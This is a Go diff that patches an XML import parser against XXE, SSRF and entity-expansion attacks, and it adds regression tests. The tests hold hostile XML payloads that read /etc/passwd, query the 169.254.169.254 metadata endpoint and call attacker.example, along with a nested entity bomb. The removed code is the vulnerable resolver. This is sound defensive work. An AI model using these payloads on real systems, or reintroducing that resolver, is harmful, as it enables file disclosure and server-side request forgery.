@@ -1,0 +1,363 @@
+diff --git a/src/infrastructure/xmlimport/import_test.go b/src/infrastructure/xmlimport/import_test.go
+index 8c5b039..e7b10e7 100644
+--- a/src/infrastructure/xmlimport/import_test.go
++++ b/src/infrastructure/xmlimport/import_test.go
+@@ -1,6 +1,8 @@
+ package xmlimport
+ 
+ import (
++	"fmt"
++	"strings"
+ 	"testing"
+ 
+ 	"github.com/stretchr/testify/assert"
+@@ -90,6 +92,80 @@ func TestParseDocumentMalformed(t *testing.T) {
+ 	}
+ }
+ 
++func TestParseDocumentExternalEntitiesRejected(t *testing.T) {
++	// External entities must never be resolved: no local file reads, no
++	// outbound network requests, no leak of server-side content.
++	cases := map[string][]byte{
++		"system file uri": []byte(`<?xml version="1.0"?>
++<!DOCTYPE inventoryImport [
++<!ENTITY xxe SYSTEM "file:///etc/passwd">
++]>
++<inventoryImport source="&xxe;">
++  <item sku="&xxe;" quantity="5"/>
++</inventoryImport>`),
++		"system raw path": []byte(`<?xml version="1.0"?>
++<!DOCTYPE inventoryImport [
++<!ENTITY xxe SYSTEM "/etc/passwd">
++]>
++<inventoryImport source="&xxe;"><item sku="A" quantity="1"/></inventoryImport>`),
++		"system http uri": []byte(`<?xml version="1.0"?>
++<!DOCTYPE inventoryImport [
++<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">
++]>
++<inventoryImport source="&xxe;"><item sku="A" quantity="1"/></inventoryImport>`),
++		"system https uri": []byte(`<?xml version="1.0"?>
++<!DOCTYPE inventoryImport [
++<!ENTITY xxe SYSTEM "https://attacker.example/collect">
++]>
++<inventoryImport source="&xxe;"><item sku="A" quantity="1"/></inventoryImport>`),
++		"public entity": []byte(`<?xml version="1.0"?>
++<!DOCTYPE inventoryImport [
++<!ENTITY xxe PUBLIC "-//W//X//" "http://attacker.example/collect">
++]>
++<inventoryImport source="&xxe;"><item sku="A" quantity="1"/></inventoryImport>`),
++		"external dtd subset": []byte(`<?xml version="1.0"?>
++<!DOCTYPE inventoryImport SYSTEM "http://attacker.example/legacy.dtd">
++<inventoryImport source="wh-north"><item sku="A" quantity="1"/></inventoryImport>`),
++	}
++
++	for name, data := range cases {
++		t.Run(name, func(t *testing.T) {
++			doc, err := ParseDocument(data)
++			assert.Error(t, err)
++			assert.Nil(t, doc)
++		})
++	}
++}
++
++func TestParseDocumentEntityExpansionBounded(t *testing.T) {
++	// Nested internal entities must not be expanded without limit.
++	data := []byte(`<?xml version="1.0"?>
++<!DOCTYPE inventoryImport [
++<!ENTITY a0 "0123456789012345678901234567890123456789012345678901234567890123456789012345678901234567890123456789">
++<!ENTITY a1 "&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;">
++<!ENTITY a2 "&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;">
++<!ENTITY a3 "&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;">
++]>
++<inventoryImport source="&a3;"><item sku="A" quantity="1"/></inventoryImport>`)
++
++	doc, err := ParseDocument(data)
++	assert.Error(t, err)
++	assert.Nil(t, doc)
++}
++
++func TestParseDocumentTooManyEntities(t *testing.T) {
++	var b strings.Builder
++	b.WriteString("<?xml version=\"1.0\"?>\n<!DOCTYPE inventoryImport [\n")
++	for i := 0; i < 500; i++ {
++		fmt.Fprintf(&b, "<!ENTITY e%d \"v%d\">\n", i, i)
++	}
++	b.WriteString("]>\n<inventoryImport source=\"wh-north\"><item sku=\"A\" quantity=\"1\"/></inventoryImport>")
++
++	doc, err := ParseDocument([]byte(b.String()))
++	assert.Error(t, err)
++	assert.Nil(t, doc)
++}
++
+ func TestParseDocumentEmptyItems(t *testing.T) {
+ 	data := []byte(`<inventoryImport source="wh-north"></inventoryImport>`)
+ 
+diff --git a/src/infrastructure/xmlimport/parser.go b/src/infrastructure/xmlimport/parser.go
+index 9969de7..fba8db0 100644
+--- a/src/infrastructure/xmlimport/parser.go
++++ b/src/infrastructure/xmlimport/parser.go
+@@ -5,13 +5,18 @@ import (
+ 	"encoding/xml"
+ 	"errors"
+ 	"fmt"
+-	"io"
+-	"net/http"
+-	"os"
+ 	"regexp"
+ 	"strconv"
+ 	"strings"
+-	"time"
++)
++
++// Bounds applied to the legacy prolog handling so that a hostile document
++// cannot exhaust memory or CPU through entity expansion.
++const (
++	maxEntityDeclarations = 100       // internal entities declared per document
++	maxEntityValue        = 64 << 10  // expanded size of a single entity value
++	maxEntityExpansion    = 256 << 10 // combined expanded size of all entities
++	maxExpandedBody       = 10 << 20  // document size after entity substitution
+ )
+ 
+ // ImportItem is a single SKU line inside an import document.
+@@ -33,11 +38,24 @@ type entityDecl struct {
+ 	Value string
+ }
+ 
+-var entityDeclRe = regexp.MustCompile(`(?s)<!ENTITY\s+([^\s>]+)\s+(SYSTEM|PUBLIC)?\s*(.*?)>`)
+-var quotedRe = regexp.MustCompile(`(?s)"((?:[^"\\]|\\.)*)"|'((?:[^'\\]|\\.)*)'`)
++var (
++	errExternalEntity    = errors.New("xmlimport: external entity references are not allowed")
++	errTooManyEntities   = errors.New("xmlimport: too many entity declarations")
++	errExpansionTooLarge = errors.New("xmlimport: entity expansion exceeds the allowed limit")
+ 
+-// ParseDocument reads an import document, applying any parameter
++	entityDeclRe = regexp.MustCompile(`(?s)<!ENTITY\s+([^\s>]+)\s+(SYSTEM|PUBLIC)?\s*(.*?)>`)
++	quotedRe     = regexp.MustCompile(`(?s)"((?:[^"\\]|\\.)*)"|'((?:[^'\\]|\\.)*)'`)
++	externalRe   = regexp.MustCompile(`\b(SYSTEM|PUBLIC)\b`)
++	numRefRe     = regexp.MustCompile(`&#(\d+);`)
++)
++
++// ParseDocument reads an import document, applying any internal parameter
+ // declarations from its prolog so legacy exports keep working.
++//
++// External entities (SYSTEM/PUBLIC) and external DTD subsets are never
++// resolved and are rejected outright: an uploaded document must not be able
++// to make the server read local files or issue network requests on its
++// behalf (XXE / SSRF).
+ func ParseDocument(data []byte) (*ImportDocument, error) {
+ 	raw := string(data)
+ 	body := raw
+@@ -53,19 +71,39 @@ func ParseDocument(data []byte) (*ImportDocument, error) {
+ 		if end < 0 {
+ 			return nil, errors.New("xmlimport: unterminated document prolog")
+ 		}
+-		subset := raw[d:end]
++		prolog := raw[d:end]
+ 		body = raw[end:]
+ 
+-		decls := parseDeclarations(subset)
++		// An external DTD subset is never fetched either.
++		declPart := prolog
++		if b := strings.Index(prolog, "["); b >= 0 {
++			declPart = prolog[:b]
++		}
++		if externalRe.MatchString(declPart) {
++			return nil, errExternalEntity
++		}
++
++		decls, err := parseDeclarations(prolog)
++		if err != nil {
++			return nil, err
++		}
+ 		resolved := map[string]string{}
++		total := 0
+ 		for _, dec := range decls {
+ 			value, err := resolveDeclaration(dec, decls)
+ 			if err != nil {
+ 				return nil, err
+ 			}
+ 			resolved[dec.Name] = value
++			total += len(value)
++		}
++		if total > maxEntityExpansion {
++			return nil, errExpansionTooLarge
++		}
++		body, err = substituteReferences(body, resolved)
++		if err != nil {
++			return nil, err
+ 		}
+-		body = substituteReferences(body, resolved)
+ 	}
+ 
+ 	var doc ImportDocument
+@@ -85,60 +123,50 @@ func ParseDocument(data []byte) (*ImportDocument, error) {
+ 	return &doc, nil
+ }
+ 
+-// parseDeclarations collects the parameter declarations of a prolog subset.
+-func parseDeclarations(subset string) []entityDecl {
++// parseDeclarations collects the internal parameter declarations of a
++// prolog subset. Declarations that reference an external resource
++// (SYSTEM or PUBLIC) are rejected: resolving them would let an uploaded
++// document read server files or reach the network.
++func parseDeclarations(subset string) ([]entityDecl, error) {
+ 	var decls []entityDecl
+ 	for _, m := range entityDeclRe.FindAllStringSubmatch(subset, -1) {
+ 		name, kind, rest := m[1], m[2], m[3]
+-		quotes := quotedRe.FindAllStringSubmatch(rest, -1)
+-		if kind == "" {
+-			if len(quotes) > 0 {
+-				v := quotes[0][1]
+-				if v == "" {
+-					v = quotes[0][2]
+-				}
+-				decls = append(decls, entityDecl{Name: name, Value: v})
+-			}
+-			continue
++		if kind == "SYSTEM" || kind == "PUBLIC" {
++			return nil, errExternalEntity
+ 		}
+-		// SYSTEM takes the URI directly; PUBLIC skips the identifier first.
+-		uri := ""
+-		if kind == "SYSTEM" && len(quotes) > 0 {
+-			uri = quotes[0][1]
+-			if uri == "" {
+-				uri = quotes[0][2]
+-			}
+-		} else if kind == "PUBLIC" && len(quotes) > 1 {
+-			uri = quotes[1][1]
+-			if uri == "" {
+-				uri = quotes[1][2]
+-			}
+-		} else if len(quotes) > 0 {
+-			uri = quotes[0][1]
+-			if uri == "" {
+-				uri = quotes[0][2]
++		quotes := quotedRe.FindAllStringSubmatch(rest, -1)
++		if len(quotes) > 0 {
++			v := quotes[0][1]
++			if v == "" {
++				v = quotes[0][2]
+ 			}
++			decls = append(decls, entityDecl{Name: name, Value: v})
+ 		}
+-		if uri == "" {
+-			continue
+-		}
+-		value := resolveURI(uri)
+-		decls = append(decls, entityDecl{Name: name, Value: value})
+ 	}
+-	return decls
++	if len(decls) > maxEntityDeclarations {
++		return nil, errTooManyEntities
++	}
++	return decls, nil
+ }
+ 
+-// resolveDeclaration expands a declaration whose value may cite another declared name.
++// resolveDeclaration expands a declaration whose value may cite another
++// declared name, bounded so nested references cannot blow up the result.
+ func resolveDeclaration(dec entityDecl, all []entityDecl) (string, error) {
+ 	value := dec.Value
+ 	for i := 0; i < 2; i++ {
+ 		changed := false
+ 		for _, other := range all {
+ 			ref := "&" + other.Name + ";"
+-			if strings.Contains(value, ref) {
+-				value = strings.ReplaceAll(value, ref, other.Value)
+-				changed = true
++			count := strings.Count(value, ref)
++			if count == 0 {
++				continue
++			}
++			projected := len(value) + count*(len(other.Value)-len(ref))
++			if projected > maxEntityValue {
++				return "", errExpansionTooLarge
+ 			}
++			value = strings.ReplaceAll(value, ref, other.Value)
++			changed = true
+ 		}
+ 		if !changed {
+ 			break
+@@ -147,60 +175,31 @@ func resolveDeclaration(dec entityDecl, all []entityDecl) (string, error) {
+ 	return value, nil
+ }
+ 
+-// resolveURI loads the target referenced by a SYSTEM or PUBLIC declaration.
+-func resolveURI(uri string) string {
+-	trimmed := strings.TrimSpace(uri)
+-	lower := strings.ToLower(trimmed)
+-
+-	var path string
+-	switch {
+-	case strings.HasPrefix(lower, "file://"):
+-		path = strings.TrimPrefix(trimmed, "file://")
+-		if strings.HasPrefix(path, "localhost/") {
+-			path = path[len("localhost/"):]
+-		}
+-	case strings.HasPrefix(lower, "http://") || strings.HasPrefix(lower, "https://"):
+-		client := &http.Client{Timeout: 5 * time.Second}
+-		resp, err := client.Get(trimmed)
+-		if err != nil {
+-			return trimmed
++// substituteReferences replaces every declared reference in the body,
++// bounding the result so entity expansion cannot exhaust memory.
++func substituteReferences(body string, resolved map[string]string) (string, error) {
++	for name, value := range resolved {
++		ref := "&" + name + ";"
++		count := strings.Count(body, ref)
++		if count == 0 {
++			continue
+ 		}
+-		defer resp.Body.Close()
+-		out, err := io.ReadAll(resp.Body)
+-		if err != nil {
+-			return trimmed
++		projected := len(body) + count*(len(value)-len(ref))
++		if projected > maxExpandedBody {
++			return "", errExpansionTooLarge
+ 		}
+-		return string(out)
+-	default:
+-		path = trimmed
+-	}
+-
+-	if path == "" {
+-		return trimmed
+-	}
+-	out, err := os.ReadFile(path)
+-	if err != nil {
+-		return trimmed
+-	}
+-	return string(out)
+-}
+-
+-// substituteReferences replaces every declared reference in the body.
+-func substituteReferences(body string, resolved map[string]string) string {
+-	for name, value := range resolved {
+-		body = strings.ReplaceAll(body, "&"+name+";", value)
++		body = strings.ReplaceAll(body, ref, value)
+ 	}
+ 
+ 	// Numeric character references.
+-	numRe := regexp.MustCompile(`&#(\d+);`)
+-	body = numRe.ReplaceAllStringFunc(body, func(ref string) string {
++	body = numRefRe.ReplaceAllStringFunc(body, func(ref string) string {
+ 		digits := strings.TrimSuffix(strings.TrimPrefix(ref, "&#"), ";")
+ 		if code, err := strconv.Atoi(digits); err == nil {
+ 			return string(rune(code))
+ 		}
+ 		return ref
+ 	})
+-	return body
++	return body, nil
+ }
+ 
+ // LoadSchema describes the expected shape of an import document.
+@@ -216,4 +215,4 @@ func LoadSchema() map[string]any {
+ 			},
+ 		},
+ 	}
+-}
+\ No newline at end of file
++}
